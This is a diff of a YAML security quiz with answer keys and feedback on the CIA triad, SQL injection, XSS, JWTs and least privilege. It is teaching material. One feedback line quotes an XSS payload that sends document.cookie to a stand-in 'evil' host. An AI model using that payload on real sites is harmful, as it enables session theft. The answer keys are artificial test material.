@@ -1,5 +1,5 @@
 title: "Security and Authentication Quiz"
-description: "Test your ability to reason about the CIA triad, web vulnerabilities, cryptographic primitives, authentication, and security design principles in realistic scenarios — not just recite definitions."
+description: "Test your ability to reason about the CIA triad, web vulnerabilities, cryptographic primitives, authentication, and security design principles in realistic scenarios, instead of only reciting definitions."
 active: true
 questions:
   - id: 1
@@ -8,10 +8,10 @@ questions:
     question: |
       Which of the following is **not** one of the three security attributes in the **CIA triad**?
     options:
-      - "Confidentiality — only authorized users can read sensitive data."
-      - "Integrity — only authorized users can modify sensitive data."
-      - "Availability — the system serves legitimate clients when needed."
-      - "Authenticity — the system can prove who sent a given message."
+      - "Confidentiality: only authorized users can read sensitive data."
+      - "Integrity: only authorized users can modify sensitive data."
+      - "Availability: the system serves legitimate clients when needed."
+      - "Authenticity: the system can prove who sent a given message."
     correct_index: 3
     option_feedback:
       0: |
@@ -20,7 +20,7 @@ questions:
         Integrity is one of the three. The triad is **C**onfidentiality, **I**ntegrity, **A**vailability.
       2: |
         Availability is one of the three. The triad is **C**onfidentiality, **I**ntegrity, **A**vailability.
-    explanation: "The CIA triad is **Confidentiality, Integrity, Availability** — the three classical attributes of information security. Authenticity (and the related properties of *non-repudiation* and *accountability*) is a real and important security goal, but it is not part of the CIA triad. Some textbooks add Authenticity as part of an extended *CIANA* or *Parkerian hexad* model — useful, but not what the standard triad refers to."
+    explanation: "The CIA triad is **Confidentiality, Integrity, Availability**, the three classical attributes of information security. Authenticity (and the related properties of *non-repudiation* and *accountability*) is a real and important security goal, but it is not part of the CIA triad. Some textbooks add Authenticity as part of an extended *CIANA* or *Parkerian hexad* model. These models are useful, but they are not what the standard triad refers to."
 
   - id: 2
     difficulty: intermediate
@@ -38,7 +38,7 @@ questions:
     difficulty: basic
     type: single
     question: |
-      Attackers exploit an unpatched server vulnerability and **download the personal records** of 147 million users — names, dates of birth, Social Security numbers. None of the data on the company's servers is altered or deleted. **Which CIA property is primarily violated?**
+      Attackers exploit an unpatched server vulnerability and **download the personal records** of 147 million users: names, dates of birth, and Social Security numbers. None of the data on the company's servers is altered or deleted. **Which CIA property is primarily violated?**
     options:
       - "Confidentiality"
       - "Integrity"
@@ -47,11 +47,11 @@ questions:
     option_feedback:
       1: |
         Integrity would mean the data was *modified* without authorization. Here the records on the company's
-        servers were not changed — they were just *read* by the wrong party.
+        servers were not changed; they were only *read* by the wrong party.
       2: |
         Availability would mean legitimate users could no longer reach the data. The company's services kept
         running normally; the breach was that strangers obtained a copy of the data.
-    explanation: "**Confidentiality** is the violation here. Sensitive data was disclosed to people who had no business reading it. Integrity would mean the data on the company's servers was changed; Availability would mean it was inaccessible to the company. This is the textbook shape of a *data exfiltration* breach (the Equifax 2017 incident is the canonical example) — pure confidentiality, with no on-server damage."
+    explanation: "**Confidentiality** is the violation here. Sensitive data was disclosed to people who had no business reading it. Integrity would mean the data on the company's servers was changed; Availability would mean it was inaccessible to the company. This is the textbook shape of a *data exfiltration* breach (the Equifax 2017 incident is a well-known example): a pure confidentiality violation, with no damage to the data on the server."
 
   - id: 4
     difficulty: basic
@@ -65,10 +65,10 @@ questions:
 
       where `<typed username>` and `<typed password>` are concatenated into the SQL string. **What is the most direct vulnerability in this code?**
     options:
-      - "SQL injection — user input becomes part of the query and can change its structure."
-      - "Cross-site scripting (XSS) — the password may be rendered into a webpage."
-      - "Denial of service — the query may be slow if the database is large."
-      - "Phishing — an attacker may steal the user's password."
+      - "SQL injection: user input becomes part of the query and can change its structure."
+      - "Cross-site scripting (XSS): the password might be rendered into a webpage."
+      - "Denial of service: the query might be slow if the database is large."
+      - "Phishing: an attacker might steal the user's password."
     correct_index: 0
     option_feedback:
       1: |
@@ -95,7 +95,7 @@ questions:
       with `name` and `pass` passed as separate arguments to the database driver. **What is the *primary* reason this prevents SQL injection?**
     options:
       - "The database driver removes dangerous characters like quotes and semicolons from the input strings before sending them."
-      - "The SQL is parsed once with placeholders, then values are bound in — so values can never become new SQL syntax."
+      - "The SQL is parsed once with placeholders, then values are bound in, so values can never become new SQL syntax."
       - "Parameterized queries are encrypted in transit, so attackers cannot see what the query looks like."
       - "The database checks each parameter against a list of known SQL keywords and rejects suspicious values."
     correct_index: 1
@@ -105,40 +105,40 @@ questions:
         The strong guarantee comes from *separation*, not *substitution*: the SQL is parsed before the values
         are even attached.
       2: |
-        Encryption in transit is a separate concern (TLS) and does not prevent injection. An attacker who
+        Encryption in transit is a separate concern (Transport Layer Security, TLS) and does not prevent injection. An attacker who
         controls the input string is already inside the trust boundary of the application, regardless of
         whether the wire is encrypted.
       3: |
-        Keyword blocklists are a classic anti-pattern — they are easy to evade with obfuscation, comments,
-        case games, and Unicode tricks. The actual mechanism is structural: the values arrive after parsing
+        Keyword blocklists are a classic anti-pattern, because they are easy to evade with obfuscation, comments,
+        changes in letter case, and Unicode tricks. The actual mechanism is structural: the values arrive after parsing
         and cannot influence the query's structure.
-    explanation: "Parameterized queries protect against SQL injection through **structural separation**: the database receives the SQL with placeholders, parses it into a query plan, and *only then* binds the parameter values into that plan. The values never traverse the SQL parser, so they cannot grow new SQL syntax (extra clauses, comments, sub-queries). Escaping and blocklisting are weaker, error-prone alternatives; parameterization is the only fix that is robust to all the corner cases."
+    explanation: "Parameterized queries protect against SQL injection through **structural separation**: the database receives the SQL with placeholders, parses it into a query plan, and *only then* binds the parameter values into that plan. The values never traverse the SQL parser, so they cannot grow new SQL syntax (extra clauses, comments, sub-queries). Escaping and blocklisting are weaker, error-prone alternatives. Parameterization is the primary fix; for the parts of a query that a placeholder cannot bind (table names, column names, `ASC` or `DESC`), map the user's choice to fixed values from an allow-list."
 
   - id: 6
     difficulty: intermediate
     type: multiple
     question: |
-      A social-media site lets users post comments and renders each comment by **interpolating the comment text directly into the HTML page**. Another user later views the post in their browser. **Which CIA properties can a successful XSS payload violate in this scenario?** (Select all that apply.)
+      A social-media site lets users post comments and renders each comment by **interpolating the comment text directly into the HTML page**. Another user later views the post in their browser. **Which CIA properties can a successful cross-site scripting (XSS) payload violate in this scenario?** (Select all that apply.)
     options:
-      - "Confidentiality — the script can read the victim's cookies, session tokens, or DOM contents and exfiltrate them."
-      - "Integrity — the script can modify the rendered page, submit forms in the victim's name, or post on their behalf."
-      - "Availability — the script could lock or wedge the victim's browser tab, though this is less common in practice."
+      - "Confidentiality: the script can read the victim's cookies, session tokens, or DOM contents and exfiltrate them."
+      - "Integrity: the script can modify the rendered page, submit forms in the victim's name, or post on their behalf."
+      - "Availability: the script could lock or freeze the victim's browser tab, though this is less common in practice."
     correct_indices: [0, 1]
     optional_indices: [2]
     option_feedback:
       0: |
-        Don't omit this one — reading cookies and session tokens is the most common goal of XSS attacks.
-        Once exfiltrated, the attacker can impersonate the victim against the trusted site.
+        Don't omit this one. Reading cookies and session tokens is a common goal of XSS attacks.
+        With the stolen tokens, the attacker can impersonate the victim against the trusted site.
       1: |
-        Don't omit this one — XSS routinely mutates the DOM, defaces pages, or fires off authenticated
-        requests as the victim (changing settings, posting comments, transferring funds in vulnerable apps).
-    explanation: "XSS primarily violates **Confidentiality** (cookies and tokens read and exfiltrated) and **Integrity** (the page is mutated and authenticated requests are issued in the victim's name). Availability violations are possible — a runaway script can wedge the victim's browser — but they are the least common goal of XSS in practice. The shared root cause with SQLi is *user-supplied data being treated as code by some downstream interpreter* (the database for SQLi, the browser for XSS); the fix in both cases is to keep code and data separate."
+        Don't omit this one. XSS routinely changes the DOM, defaces pages, or sends authenticated
+        requests as the victim (e.g., changing settings, posting comments, or transferring funds in vulnerable apps).
+    explanation: "XSS primarily violates **Confidentiality** (cookies and tokens read and exfiltrated) and **Integrity** (the page is mutated and authenticated requests are issued in the victim's name). Availability violations are possible (a runaway script can freeze the victim's browser), but they are a less common goal of XSS in practice. The shared root cause with SQL injection (SQLi) is *user-supplied data being treated as code by some downstream interpreter* (the database for SQLi, the browser for XSS); the fix in both cases is to keep code and data separate."
 
   - id: 7
     difficulty: intermediate
     type: single
     question: |
-      Your team is shipping a comments feature on a blog. **Which defense most directly prevents XSS attacks via the comment field?**
+      Your team is shipping a comments feature on a blog. **Which defense most directly prevents cross-site scripting (XSS) attacks via the comment field?**
     options:
       - "Limit each comment to 280 characters so payloads are too short to do real damage."
       - "Reject any comment whose text contains the word `script`, case-insensitively."
@@ -147,7 +147,7 @@ questions:
     correct_index: 2
     option_feedback:
       0: |
-        Length limits don't help — `<script>fetch('//evil/?c='+document.cookie)</script>` already fits in
+        Length limits don't help: `<script>fetch('//evil/?c='+document.cookie)</script>` already fits in
         well under 280 characters, and so do most worm payloads. The vulnerability is about content, not
         size.
       1: |
@@ -158,7 +158,7 @@ questions:
         Storing the comment in a different table affects how data is laid out at rest, but it doesn't
         change how the comment is *rendered*. The XSS happens at render time, in the victim's browser, when
         the attacker-supplied HTML is interpolated into the page.
-    explanation: "The primary fix for XSS is **output encoding**: when user-supplied content is rendered into HTML, escape the metacharacters so the browser interprets them as text, not as tag boundaries. Modern templating engines (React JSX, Vue `{{ }}`, Django, Jinja2) escape by default — XSS bugs typically appear when developers explicitly *bypass* the escaping (`dangerouslySetInnerHTML`, `mark_safe`, `|safe`, `v-html`). Layered defenses (a strict Content Security Policy, `HttpOnly` cookies for session tokens) help in depth, but escaping at the rendering boundary is the foundation."
+    explanation: "The primary fix for XSS is **output encoding**: when user-supplied content is rendered into HTML, escape the metacharacters so the browser interprets them as text, not as tag boundaries. Modern templating engines (React JSX, Vue `{{ }}`, Django, Jinja2 as Flask configures it) escape by default. XSS bugs typically appear when developers explicitly *bypass* the escaping (`dangerouslySetInnerHTML`, `mark_safe`, `|safe`, `v-html`). Layered defenses (a strict Content Security Policy, `HttpOnly` cookies for session tokens) help in depth, but escaping at the rendering boundary is the foundation."
 
   - id: 8
     difficulty: intermediate
@@ -167,22 +167,22 @@ questions:
       A startup announces a new "proprietary, never-before-published" encryption algorithm that they claim is unbreakable because *"nobody knows how it works"*. **What is the most fundamental problem with this approach to security?**
     options:
       - "The algorithm is probably slow because it has not been optimized."
-      - "It violates Open Design — security must rest on key secrecy, not on the algorithm being hidden."
+      - "It violates Open Design: security must rest on key secrecy, not on the algorithm being hidden."
       - "The algorithm cannot be patented, so the startup will lose competitive advantage."
       - "Custom algorithms are illegal under most national export-control laws."
     correct_index: 1
     option_feedback:
       0: |
         Performance is a legitimate but secondary concern. The deeper problem is that the *security*
-        depends on the design staying hidden — and designs do not stay hidden.
+        depends on the design staying hidden, and designs do not stay hidden.
       2: |
         Patent considerations are a business question. The security question is whether the design will
-        survive contact with attackers, and a hidden algorithm has not been tested.
+        hold up against attackers, and a hidden algorithm has not been tested.
       3: |
-        Some encryption algorithms are subject to export restrictions, but most are not — and that is not
+        Some encryption algorithms are subject to export restrictions, but most are not, and export rules are not
         what makes obscurity-based security a bad foundation. The issue is that the design *will* be
-        reverse-engineered, and then the algorithm has nothing left.
-    explanation: "This is the classic *Security through Obscurity* anti-pattern. **Open Design** says the security of a system must rest on something that stays secret even when the design is public — typically a key. AES, RSA, and TLS are all openly published; their security depends on the secrecy of *keys*, not algorithms. Public scrutiny is not a bug — it is the mechanism by which weaknesses are discovered and patched. A 'secret algorithm' has had none of that scrutiny and will fall to the first determined attacker who reverses it."
+        reverse-engineered, and then the algorithm has no protection left.
+    explanation: "This is the classic *Security through Obscurity* anti-pattern. **Open Design** says the security of a system must rest on something that stays secret even when the design is public, typically a key. AES, RSA, and TLS are all openly published; their security depends on the secrecy of *keys*, not algorithms. Public scrutiny is how weaknesses are discovered and patched. A 'secret algorithm' has had none of that scrutiny and will likely be broken by the first determined attacker who reverse-engineers it."
 
   - id: 9
     difficulty: intermediate
@@ -190,8 +190,8 @@ questions:
     question: |
       Two scenarios. (1) A research team has just designed a new public-key signature scheme and wants to know whether it is secure. (2) A company is about to deploy a production system using a well-studied existing TLS library. **Which is the right disclosure stance for each?**
     options:
-      - "Both should hide all details — secrecy is always the safest default."
-      - "Both should publish all details — transparency is always the safest default."
+      - "Both should hide all details, because secrecy is always the safest default."
+      - "Both should publish all details, because transparency is always the safest default."
       - "Publish the algorithm for scrutiny; keep production framework versions and config non-public."
       - "The research team should keep its algorithm secret to maintain competitive advantage; the production company should publish its full configuration so that white-hat researchers can audit it."
     correct_index: 2
@@ -202,12 +202,12 @@ questions:
         attackers do.
       1: |
         Publishing the *design* of a new algorithm is right. Publishing the *exact running version and
-        configuration* of a production deployment hands attackers a free reconnaissance map — known
-        vulnerabilities in specific framework versions become trivial to weaponize.
+        configuration* of a production deployment hands attackers a free reconnaissance map: known
+        vulnerabilities in specific framework versions become easy to exploit.
       3: |
         This inverts both rules. A new algorithm without scrutiny is fragile; publishing exact production
-        config invites attackers to map known CVEs onto your deployment.
-    explanation: "The two stances apply to different layers, so they don't contradict. A new design needs **public scrutiny** so the community finds weaknesses before attackers do; a deployed system benefits from **complementary obscurity** — hiding specific framework versions and config so opportunistic exploits get no free aim. The *foundation* (algorithm, protocol) must be open; the *deployment specifics* (versions, ports, paths) can reasonably stay hidden as defense in depth on top of it."
+        config invites attackers to match published vulnerabilities (CVE entries) to your deployment.
+    explanation: "The two stances apply to different layers, so they don't contradict. A new design needs **public scrutiny** so the community finds weaknesses before attackers do; a deployed system benefits from **complementary obscurity**: hiding specific framework versions and config so that opportunistic attackers cannot easily pick a matching exploit. The *foundation* (algorithm, protocol) must be open; the *deployment specifics* (versions, ports, paths) can reasonably stay hidden as defense in depth on top of it."
 
   - id: 10
     difficulty: basic
@@ -215,10 +215,10 @@ questions:
     question: |
       Alice wants to send a private message to Bob that only Bob can read, using **public-key cryptography**. Whose key, and which one, should Alice use to encrypt the message?
     options:
-      - "Alice's private key — only she can sign messages."
-      - "Alice's public key — anyone can use it."
-      - "Bob's private key — only Bob can decrypt with it."
-      - "Bob's public key — only Bob's private key can decrypt it."
+      - "Alice's private key, because only she can sign messages."
+      - "Alice's public key, because anyone can use it."
+      - "Bob's private key, because only Bob can decrypt with it."
+      - "Bob's public key, because only Bob's private key can decrypt it."
     correct_index: 3
     option_feedback:
       0: |
@@ -229,9 +229,9 @@ questions:
         If Alice encrypts with her own *public* key, only her own *private* key can decrypt. Bob would not
         be able to read it.
       2: |
-        Alice does not have Bob's private key (and should not — that is the whole point of "private").
+        Alice does not have Bob's private key (and should not have it; that is the whole point of "private").
         Encrypting *to* Bob is done with his *public* key.
-    explanation: "To send a message that only Bob can read, encrypt with **Bob's public key**. Anyone may have that key, so Alice can use it without prior secret sharing — but only Bob's matching *private* key (which only Bob holds) can decrypt the resulting ciphertext. This is what makes public-key cryptography solve the *key-distribution problem* that symmetric encryption suffers from: no shared secret needs to be established before private communication can begin."
+    explanation: "To send a message that only Bob can read, encrypt with **Bob's public key**. Anyone can have that key, so Alice can use it without sharing a secret first. However, only Bob's matching *private* key (which only Bob holds) can decrypt the resulting ciphertext. This is how public-key cryptography solves the *key-distribution problem* of symmetric encryption: no shared secret needs to be established before private communication can begin."
 
   - id: 11
     difficulty: intermediate
@@ -259,41 +259,41 @@ questions:
     correct_indices: [0, 1]
     option_feedback:
       0: |
-        Don't omit this one — slow password hashing on every request is a real performance problem. The
-        whole point of session IDs and JWTs is to amortize the password check.
+        Don't omit this one. Slow password hashing on every request is a real performance problem. Session
+        IDs and JSON Web Tokens (JWTs) exist so that the expensive password check runs only once per login.
       1: |
-        Don't omit this one — keeping the cleartext password live in memory and sending it on every
+        Don't omit this one. Keeping the cleartext password in memory and sending it on every
         request multiplies the chances of it being exposed. Each additional request is another opportunity to leak the password into a log file, debug trace, or proxy header.
       2: |
         Query length is irrelevant. The problems are performance and security exposure, not SQL aesthetics.
       3: |
-        Putting passwords in URL query strings is a well-known anti-pattern — URLs are logged on servers,
-        proxies, browser history, and referer headers. This option is the opposite of helpful.
-    explanation: "Sending the password on every request is **slow** (passwords are deliberately hashed with a slow algorithm — bcrypt, Argon2 — that is fine to run on login but expensive to repeat on every API call: tens of milliseconds of CPU per call) and **insecure** (the reusable credential is repeatedly handled by the client and server, creating more opportunities to leak; HTTPS protects it in transit). The standard fix is to authenticate *once*, then issue a short-lived session token (a session ID or JWT) that rides on subsequent requests in the client's place."
+        Putting passwords in URL query strings is a well-known anti-pattern, because URLs are recorded in server
+        and proxy logs, browser history, and referer headers. This option makes the design less secure, not more.
+    explanation: "Sending the password on every request is **slow** (passwords are deliberately hashed with a slow algorithm, such as bcrypt or Argon2, that is fine to run on login but expensive to repeat on every API call: tens of milliseconds of CPU per call) and **insecure** (the reusable credential is repeatedly handled by the client and server, creating more opportunities to leak; HTTPS protects it in transit). The standard fix is to authenticate *once*, then issue a short-lived session token (a session ID or JWT) that the client sends on later requests instead of the password."
 
   - id: 13
     difficulty: advanced
     type: single
     question: |
-      A web app stores its session tokens in **`HttpOnly` cookies** and reads them only on the server. A teammate concludes: *"That makes the app immune to XSS — the script can't read the cookie, so we're safe."* **What is wrong with this conclusion?**
+      A web app stores its session tokens in **`HttpOnly` cookies** and reads them only on the server. A teammate concludes: *"That makes the app immune to XSS: the script can't read the cookie, so we're safe."* **What is wrong with this conclusion?**
     options:
-      - "Nothing — `HttpOnly` cookies fully neutralize XSS attacks."
-      - "`HttpOnly` blocks theft of the cookie, not use — the script can still ride the session."
+      - "Nothing, because `HttpOnly` cookies fully neutralize XSS attacks."
+      - "`HttpOnly` blocks theft of the cookie, not its use; the script can still ride the session."
       - "`HttpOnly` cookies are a deprecated standard and modern browsers no longer honor them."
       - "`HttpOnly` is only effective on Chromium browsers; other browsers ignore the flag."
     correct_index: 1
     option_feedback:
       0: |
         XSS gives the attacker code execution inside the trusted page. Even without reading the cookie,
-        that code can do anything the legitimate page can do — including issuing authenticated requests
-        that the browser will attach the cookie to automatically.
+        that code can do anything the legitimate page can do, including issuing authenticated requests
+        to which the browser attaches the cookie automatically.
       2: |
         `HttpOnly` is a long-standing, fully supported cookie attribute. The teammate's mistake is
         conceptual, not about browser support.
       3: |
         `HttpOnly` is supported by every major browser. The error is in confusing *theft* of the token
         with *use* of the session.
-    explanation: "`HttpOnly` is a valuable defense — it prevents JavaScript from *reading* the session ID and exfiltrating it — but it does **not** prevent the script from *using* the session. A script running in the trusted origin can call `fetch('/api/...', { credentials: 'include' })` and the browser will attach the cookie automatically. So the attacker rides the session in the victim's browser without ever touching the raw token (sometimes called *session-riding*), and the script can still read other secrets in the DOM, deface the page, etc. Layered defenses — strict CSP, output encoding to prevent XSS in the first place, appropriate controls for sensitive actions — are needed; `HttpOnly` alone is not enough. `SameSite` helps against cross-site request forgery, but not requests issued by XSS already running in the trusted origin."
+    explanation: "`HttpOnly` is a valuable defense (it prevents JavaScript from *reading* the session ID and exfiltrating it), but it does **not** prevent the script from *using* the session. A script running in the trusted origin can call `fetch('/api/...', { credentials: 'include' })` and the browser will attach the cookie automatically. So the attacker rides the session in the victim's browser without ever touching the raw token (sometimes called *session-riding*), and the script can still read other secrets in the DOM, deface the page, etc. Layered defenses are needed: a strict Content Security Policy (CSP), output encoding to prevent XSS in the first place, and appropriate controls for sensitive actions. `HttpOnly` alone is not enough. `SameSite` helps against cross-site request forgery, but not requests issued by XSS already running in the trusted origin."
 
   - id: 14
     difficulty: advanced
@@ -301,31 +301,31 @@ questions:
     question: |
       Which of the following are **accurate trade-offs** of using a JSON Web Token (JWT) instead of a server-managed session cookie? (Select all that apply.)
     options:
-      - "JWTs are **stateless on the server** — no session store to consult, so horizontal scaling is easier."
-      - "JWTs are **harder to revoke before expiry** — a stolen JWT stays valid until its `exp` time."
-      - "JWTs in `localStorage` are **readable by any script** — XSS can exfiltrate the token."
-      - "JWTs are **mathematically unforgeable even without a key** — anyone can verify them but no one can construct a valid one."
+      - "JWTs are **stateless on the server**: no session store to consult, so horizontal scaling is easier."
+      - "JWTs are **harder to revoke before expiry**: a stolen JWT stays valid until its `exp` time."
+      - "JWTs in `localStorage` are **readable by any script**, so XSS can exfiltrate the token."
+      - "JWTs are **mathematically unforgeable even without a key**: anyone can verify them, but no one can construct a valid one."
       - "JWTs **eliminate** the need for HTTPS, because the signature already protects against tampering."
     correct_indices: [0, 1, 2]
     option_feedback:
       0: |
-        Don't omit — statelessness is the headline JWT advantage. No session store means no shared
+        Don't omit this one. Statelessness is the main JWT advantage. No session store means no shared
         coordination between backends.
       1: |
-        Don't omit — revocation is the headline JWT *disadvantage*. A stolen JWT is good until it expires;
-        you cannot just "log it out" of a database the way you can a session ID.
+        Don't omit this one. Revocation is the main JWT *disadvantage*. A stolen JWT stays valid until it expires;
+        you cannot simply "log it out" of a database the way you can a session ID.
       2: |
-        Don't omit — `localStorage` is XSS-readable, which makes JWTs in `localStorage` worse than
+        Don't omit this one. Any script injected through XSS can read `localStorage`, which makes JWTs in `localStorage` worse than
         `HttpOnly` cookies. The choice of *where to store* the JWT matters as much as the choice between
         JWTs and session cookies.
       3: |
         Forgery resistance comes from the *signing key* held by the server. Anyone with the key can forge
         a JWT; "no one can forge it" is wrong without that qualification.
       4: |
-        TLS protects the *transport* — confidentiality of the request body, the URL, and the bearer token
+        TLS protects the *transport*: the confidentiality of the request body, the URL, and the bearer token
         itself in flight. A JWT signature does not cover any of that. Always use HTTPS regardless of
         token format.
-    explanation: "JWTs trade a server-side session store for a *signed*, client-side token. The headline benefit is statelessness (no shared session store between backends — easier horizontal scaling). The headline costs are difficulty of revocation (no centralized 'log out' before `exp` — standard mitigations are short expiries plus a separate refresh-token mechanism) and the storage problem (`localStorage` is XSS-readable; storing the JWT in an `HttpOnly` + `SameSite` cookie reduces this risk back toward session-cookie levels). Two things JWTs do **not** do: they don't eliminate the need for HTTPS, and they don't prevent forgery without key secrecy — anyone holding the signing key can mint a valid token."
+    explanation: "JWTs trade a server-side session store for a *signed*, client-side token. The main benefit is statelessness (no shared session store between backends, so horizontal scaling is easier). The main costs are difficulty of revocation (no centralized 'log out' before `exp`; standard mitigations are short expiries plus a separate refresh-token mechanism) and the storage problem (`localStorage` is XSS-readable; storing the JWT in an `HttpOnly` + `SameSite` cookie reduces this risk back toward session-cookie levels). Two things JWTs do **not** do: they don't eliminate the need for HTTPS, and they don't prevent forgery without key secrecy, because anyone holding the signing key can mint a valid token."
 
   - id: 15
     difficulty: intermediate
@@ -333,7 +333,7 @@ questions:
     question: |
       You are designing a small e-commerce backend with four components: a **Product Display** service, an **Email Notification** service, an **Image Upload** service, and a **System Backup** service. Following the **Principle of Least Privilege**, which permission set is most appropriate for the **Email Notification** service?
     options:
-      - "Full read/write access to every database table, plus access to the email-sending API — so it can pull whatever data it needs for the email body."
+      - "Full read/write access to every database table, plus access to the email-sending API, so it can pull whatever data it needs for the email body."
       - "Send-only access to the email-sending API and no database access; data is passed in the request."
       - "Read-only access to every database table, plus access to the email-sending API."
       - "Root access to the underlying host, since email queues sometimes need OS-level tuning."
@@ -341,17 +341,17 @@ questions:
     option_feedback:
       0: |
         Full read/write to every table is the *opposite* of least privilege. If the notification service
-        is compromised, the attacker now owns the entire database. The notification service does not need
+        is compromised, the attacker now controls the entire database. The notification service does not need
         to write to *any* table to send an email.
       2: |
         Read-only-everywhere is better than read/write-everywhere, but still gives an attacker who
         compromises the notification service a free dump of every table. The data the email needs should
         be passed in (or fetched from a narrow read-only view), not retrieved by querying every table.
       3: |
-        Root on the host is the worst possible answer — it is the upper bound of privilege, not the lower
+        Root on the host is the worst possible answer, because it is the upper bound of privilege, not the lower
         bound. OS-level tuning of email queues should be done by an explicit admin process, not by the
         running service.
-    explanation: "The Email Notification service has one job: send email. It needs **only** the credential for the email-sending API and **no** database access. If it is later compromised — through a vulnerable dependency, a misconfigured handler, an injected payload — the blast radius is limited to whatever harm that one credential can do (sending unwanted email), not to the whole database. The pattern generalizes: each component holds the narrowest set of permissions that lets it do its job. AWS IAM, GCP IAM, and Kubernetes RBAC are all designed around this model."
+    explanation: "The Email Notification service has one job: send email. It needs **only** the credential for the email-sending API and **no** database access. If it is later compromised (e.g., through a vulnerable dependency, a misconfigured handler, or an injected payload), the blast radius is limited to whatever harm that one credential can do (sending unwanted email), not to the whole database. The pattern generalizes: each component holds the narrowest set of permissions that lets it do its job. AWS Identity and Access Management (IAM), GCP IAM, and Kubernetes role-based access control (RBAC) are all designed around this model."
 
   - id: 16
     difficulty: intermediate
@@ -364,7 +364,7 @@ questions:
       - "The model gave the attacker too many physical capabilities."
     correct_index: 0
     option_feedback: {"1": "Restricting misuse can be a legitimate goal; the problem is the omitted attack action.", "2": "The deployed phone exposes a physical control, so physical actions belong in its threat model.", "3": "The model underestimated what the attacker could do."}
-    explanation: "Threat modeling must include plausible actions against the deployed system. A removable cover does not enforce the dialing policy against someone who can remove it. Do not use 911-1119 as a normal US seven-digit-number counterexample: 911 is a reserved emergency code."
+    explanation: "Threat modeling must include plausible actions against the deployed system. A removable cover does not enforce the dialing policy against someone who can remove it."
 
   - id: 17
     difficulty: intermediate
@@ -381,7 +381,7 @@ questions:
       1: "Installing and running a program nobody authorized changes what production machines do. That is an unauthorized modification of the system."
       2: "The crashed proxy belonged to OpenAI, so it is not evidence about Hugging Face. A crash also concerns availability rather than integrity."
       3: "Changing a repository is an unauthorized modification even though the pull request was closed unmerged. Integrity is violated by the change itself, not only by a shipped change."
-    explanation: "Integrity means only authorized parties may change data, and the software and configuration that process it. A control program installed on production workers and a modified private repository are both unauthorized changes at Hugging Face. Downloads violate confidentiality, and the proxy outage was an availability failure of a different organization's system."
+    explanation: "Integrity means that only authorized parties can change the data, or the software and configuration that process it. A control program installed on production workers and a modified private repository are both unauthorized changes at Hugging Face. Downloads violate confidentiality, and the proxy outage was an availability failure of a different organization's system."
 
   - id: 18
     difficulty: intermediate
@@ -397,7 +397,7 @@ questions:
       0: "Two-factor authentication guards the login page, but these uploads used an already-issued token, which skips it. Knowing who uploaded a file does not make parsing it safe."
       1: "Encryption protects data in transit from eavesdroppers. The crafted file arrived intact; the damage came from what the worker did when it parsed the file."
       3: "Hiding an address is security through obscurity, and the attacker never needed it: the upload service delivered the crafted file to the worker."
-    explanation: "The danger lay in processing input that someone else wrote, inside a process that held secrets. A boundary around the parser, enforced by an isolated sandbox with no secrets, holds even when the uploader is authenticated, because it limits what parsing can reach. Identity checks, transport encryption, and hidden addresses all act on something other than the parsing step. The 2026 Hugging Face case study in this chapter followed exactly this path."
+    explanation: "The danger lay in processing input that someone else wrote, inside a process that held secrets. A boundary around the parser, enforced by an isolated sandbox with no secrets, holds even when the uploader is authenticated, because it limits what parsing can reach. Identity checks, transport encryption, and hidden addresses all act on something other than the parsing step. The 2026 Hugging Face incident followed exactly this path."
 
   - id: 19
     difficulty: advanced
@@ -407,10 +407,10 @@ questions:
       - "Stop each submission after 60 seconds, so that malicious code has no time to use the gradebook key."
       - "Run submissions in containers with no secrets or network; a separate service posts only the test results."
       - "Scan every submission with antivirus software before the autograder runs any of its tests."
-      - "Reject any submission whose source code contains words such as import os or subprocess."
+      - "Reject any submission whose source code contains words such as `import os` or `subprocess`."
     correct_index: 1
     option_feedback:
       0: "Reading an environment variable and calling an API takes milliseconds. A time limit protects availability, not the key."
       2: "New code written for one course has no known signature for antivirus software to match, and the key stays in reach of anything that slips through."
       3: "Keyword blocklists are easy to evade with indirection or encoding, and they leave the key in reach of any code that slips through. The fix is to remove what the code can reach."
-    explanation: "The autograder has the dataset worker's shape: it executes input that someone else wrote, in a process that holds a powerful credential. Isolating the submission with no secrets or network is a trust boundary around the untrusted code, and moving the gradebook key to a separate service applies least privilege. Together they shrink the blast radius from the whole gradebook to one submission's own test result."
+    explanation: "The autograder has a dangerous shape: it executes input that someone else wrote, in a process that holds a powerful credential. Isolating the submission with no secrets or network is a trust boundary around the untrusted code, and moving the gradebook key to a separate service applies least privilege. Together they shrink the blast radius from the whole gradebook to one submission's own test result."
